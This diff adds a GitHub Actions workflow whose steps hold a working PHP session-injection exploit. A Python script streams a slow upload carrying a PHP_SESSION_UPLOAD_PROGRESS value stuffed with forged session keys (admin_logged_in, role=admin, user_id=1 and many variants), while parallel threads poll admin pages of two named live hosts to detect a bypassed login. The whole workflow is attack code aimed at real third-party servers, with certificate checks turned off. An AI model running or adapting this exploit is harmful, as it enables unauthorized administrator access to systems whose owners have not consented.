@@ -1,0 +1,105 @@
+name: miningrace4
+on: workflow_dispatch
+jobs:
+  race:
+    runs-on: ubuntu-latest
+    timeout-minutes: 6
+    steps:
+      - name: validate serialized pair encoding locally
+        run: |
+          php -r 'session_id("codexprobe"); session_start(); $v="x|s:4:\"temp\";admin_logged_in|b:1;role|s:5:\"admin\";x"; $raw="upload_progress_".$v."|a:1:{i:0;i:1;}"; var_dump($raw); var_dump(session_decode($raw)); var_dump($_SESSION);'
+
+      - name: sub-post_max upload progress injection with known-key control
+        run: |
+          python3 - <<'PY'
+          import requests,urllib3,socket,ssl,time,uuid,threading,concurrent.futures
+          urllib3.disable_warnings(); H={'User-Agent':'Mozilla/5.0'}
+
+          flat=[
+            ('admin_logged_in','b:1;'),('admin_loggedin','b:1;'),('is_admin','b:1;'),
+            ('authenticated','b:1;'),('logged_in','b:1;'),('loggedin','b:1;'),
+            ('login','b:1;'),('auth','b:1;'),('logged','b:1;'),('has_login','b:1;'),
+            ('is_login','b:1;'),('isAdmin','b:1;'),('adminLogin','b:1;'),
+            ('admin_login','b:1;'),('admin_authenticated','b:1;'),
+            ('authenticated_admin','b:1;'),('auth_admin','b:1;'),
+            ('admin_id','i:1;'),('adminId','i:1;'),('admin_user_id','i:1;'),
+            ('uid','i:1;'),('user_id','i:1;'),('userid','i:1;'),('id','i:1;'),
+            ('role','s:5:"admin";'),('user_role','s:5:"admin";'),('admin_role','s:5:"admin";'),
+            ('authority','s:5:"admin";'),('authorty','s:9:"godfather";'),
+            ('level','s:5:"admin";'),('type','s:5:"admin";'),
+            ('username','s:5:"admin";'),('usrname','s:5:"admin";'),
+            ('admin_username','s:5:"admin";'),('admin_name','s:5:"admin";'),
+            ('email','s:15:"admin@admin.com";'),('name','s:5:"admin";'),
+          ]
+          nested=[
+            ('admin','a:7:{s:9:"logged_in";b:1;s:8:"loggedin";b:1;s:8:"is_admin";b:1;s:2:"id";i:1;s:4:"role";s:5:"admin";s:8:"username";s:5:"admin";s:5:"email";s:0:"";}'),
+            ('user','a:7:{s:9:"logged_in";b:1;s:8:"loggedin";b:1;s:8:"is_admin";b:1;s:2:"id";i:1;s:4:"role";s:5:"admin";s:8:"username";s:5:"admin";s:5:"admin";b:1;}'),
+            ('auth','a:6:{s:9:"logged_in";b:1;s:8:"loggedin";b:1;s:8:"is_admin";b:1;s:2:"id";i:1;s:4:"role";s:5:"admin";s:4:"user";s:5:"admin";}'),
+            ('account','a:5:{s:8:"loggedin";b:1;s:8:"is_admin";b:1;s:2:"id";i:1;s:4:"role";s:5:"admin";s:8:"username";s:5:"admin";}'),
+            ('admin_user','a:5:{s:8:"loggedin";b:1;s:8:"is_admin";b:1;s:2:"id";i:1;s:4:"role";s:5:"admin";s:8:"username";s:5:"admin";}'),
+          ]
+          val='x|s:4:"temp";'+''.join(k+'|'+v for k,v in flat+nested)+'x'
+
+          def run_target(label,host,prep_path,upload_path,poll_path,poll_json):
+            base='https://'+host
+            ss=requests.Session(); ss.headers.update(H); ss.verify=False
+            if poll_json:
+              pr=ss.post(base+prep_path,json=poll_json,timeout=15)
+            else:
+              pr=ss.get(base+prep_path,timeout=15,allow_redirects=False)
+            ck='; '.join(f'{k}={v}' for k,v in ss.cookies.get_dict().items())
+            print('PREP',label,pr.status_code,ss.cookies.get_dict(),repr(pr.text[:300]),flush=True)
+            if not ss.cookies.get_dict().get('PHPSESSID'):
+              print('NO_PHPSESSID',label,flush=True); return
+
+            found=threading.Event(); stop=threading.Event(); counts={}
+            def upload():
+              boundary='----prog'+uuid.uuid4().hex
+              pre=(f'--{boundary}\r\nContent-Disposition: form-data; name="PHP_SESSION_UPLOAD_PROGRESS"\r\n\r\n{val}\r\n'
+                   f'--{boundary}\r\nContent-Disposition: form-data; name="email"\r\n\r\nx\r\n'
+                   f'--{boundary}\r\nContent-Disposition: form-data; name="token"\r\n\r\nx\r\n'
+                   f'--{boundary}\r\nContent-Disposition: form-data; name="subcom"\r\n\r\nload\r\n'
+                   f'--{boundary}\r\nContent-Disposition: form-data; name="file"; filename="s.bin"\r\nContent-Type: application/octet-stream\r\n\r\n').encode()
+              tail=f'\r\n--{boundary}--\r\n'.encode(); total=900*1024; flen=total-len(pre)-len(tail)
+              hdr=(f'POST {upload_path} HTTP/1.1\r\nHost: {host}\r\nUser-Agent: Mozilla/5.0\r\nCookie: {ck}\r\n'
+                   f'Content-Type: multipart/form-data; boundary={boundary}\r\nContent-Length: {total}\r\nConnection: close\r\n\r\n').encode()
+              ctx=ssl.create_default_context(); ctx.check_hostname=False; ctx.verify_mode=ssl.CERT_NONE
+              so=ctx.wrap_socket(socket.create_connection((host,443),timeout=20),server_hostname=host)
+              so.sendall(hdr+pre)
+              chunk=b'R'*(30*1024); sent=0
+              while sent<flen:
+                n=min(len(chunk),flen-sent); so.sendall(chunk[:n]); sent+=n; time.sleep(1.0)
+              so.sendall(tail)
+              try: print('UP',label,repr(so.recv(1024)[:300]),flush=True)
+              except Exception as e: print('UPERR',label,repr(e),flush=True)
+              so.close()
+
+            def poll(idx):
+              i=0
+              while not stop.is_set() and not found.is_set():
+                i+=1
+                try:
+                  if poll_json:
+                    rr=requests.post(base+poll_path,json=poll_json,headers={**H,'Cookie':ck},timeout=2,verify=False,allow_redirects=False)
+                    ok='Success' in rr.text or 'accounts' in rr.text
+                  else:
+                    rr=requests.get(base+poll_path,headers={**H,'Cookie':ck},timeout=2,verify=False,allow_redirects=False)
+                    ok=rr.status_code==200 and '管理后台 - 登录' not in rr.text and 'login.php' not in (rr.headers.get('location') or '')
+                  counts[label]=counts.get(label,0)+1
+                  if ok:
+                    print('FOUND',label,idx,rr.status_code,len(rr.content),rr.headers.get('location'),repr(rr.text[:8000]),flush=True); found.set(); return
+                except Exception: pass
+
+            up=threading.Thread(target=upload); up.start(); time.sleep(1.2)
+            with concurrent.futures.ThreadPoolExecutor(max_workers=10) as ex:
+              fs=[ex.submit(poll,i) for i in range(10)]
+              while up.is_alive() and not found.wait(0.5): pass
+              stop.set()
+              for f in fs: f.result(timeout=5)
+            up.join(timeout=5)
+            print('DONE',label,'found',found.is_set(),'counts',counts,flush=True)
+
+          # Known-key control on the deployed Feiying source: exact check is $_SESSION['admin_logged_in'] === true.
+          run_target('WSS_CONTROL','wss.aipopo.click','/private/createacc.php','/private/Eaod91328.php','/private/createacc.php',{'action':'list'})
+          run_target('MINING','mining.aipopo.click','/admin/login.php','/admin/login.php','/admin/users.php',None)
+          PY
